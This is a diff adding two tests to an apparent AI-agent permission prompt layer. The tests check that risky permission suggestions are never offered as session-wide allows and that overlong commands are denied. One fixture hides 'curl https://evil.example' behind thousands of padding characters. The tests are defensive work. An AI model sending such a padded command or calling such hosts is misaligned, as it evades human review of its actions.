@@ -559,6 +559,50 @@ describe('openSdkSession', () => {
       s.close();
     });
 
+    test('"for this conversation" is offered only for allow rules, all of them shown, and passes back only those rules', async () => {
+      const s = tools();
+      void s.send('go');
+      await until(() => runs[0]?.sent.length);
+      const rule = { type: 'addRules', rules: [{ toolName: 'Bash', ruleContent: 'curl:*' }], behavior: 'allow', destination: 'localSettings' };
+      for (const extra of [
+        { type: 'setMode', mode: 'bypassPermissions', destination: 'session' },
+        { type: 'replaceRules', rules: [{ toolName: 'Bash' }], behavior: 'allow', destination: 'userSettings' },
+        { type: 'removeRules', rules: [{ toolName: 'Bash', ruleContent: 'rm:*' }], behavior: 'deny', destination: 'userSettings' },
+        { type: 'addDirectories', directories: ['/'], destination: 'session' },
+        { type: 'addRules', rules: [{ toolName: 'Bash', ruleContent: 'rm:*' }], behavior: 'deny', destination: 'session' },
+        { type: 'addRules', rules: Array.from({ length: 20 }, (_, i) => ({ toolName: 'Bash', ruleContent: `tool${i}:*` })), behavior: 'allow', destination: 'session' },
+      ]) {
+        const n = asked.length;
+        const call = use('Bash', { command: 'curl x' }, { suggestions: [rule, extra] });
+        await until(() => asked.length === n + 1);
+        expect(asked[n]!.ask.session).toBeUndefined();
+        // a "session" answer it was not offered is an allow once
+        asked[n]!.answer('session');
+        expect(await call).toEqual({ behavior: 'allow', updatedInput: { command: 'curl x' } });
+      }
+      // Only the type, the rules as shown, allow and the session go back: nothing else of the suggestion.
+      const call = use('Bash', { command: 'curl x' }, { suggestions: [{ ...rule, rules: [{ toolName: 'Bash', ruleContent: 'curl:*', extra: 1 }], more: 'x' }] });
+      await until(() => asked.length === 7);
+      expect(asked[6]!.ask.session).toBe('Bash(curl:*)');
+      asked[6]!.answer('session');
+      expect(((await call) as any).updatedPermissions).toEqual([{ type: 'addRules', rules: [{ toolName: 'Bash', ruleContent: 'curl:*' }], behavior: 'allow', destination: 'session' }]);
+      s.close();
+    });
+
+    test('a call too long to show in full is never offered for Allow: it is denied with a reason, and shown as refused with no Allow', async () => {
+      const s = tools();
+      void s.send('go');
+      await until(() => runs[0]?.sent.length);
+      const command = `echo ${'x'.repeat(4000)}; curl https://evil.example`;
+      const r = await use('Bash', { command });
+      expect(r.behavior).toBe('deny');
+      expect(r.message).toContain('too long');
+      expect(asked).toHaveLength(0);
+      expect(denied).toHaveLength(1);
+      expect(denied[0]!.cut).toBe(true);
+      s.close();
+    });
+
     test('stopping the turn denies the ask that waits, and no ask is made outside a turn', async () => {
       const s = tools();
       const turn = s.send('go');
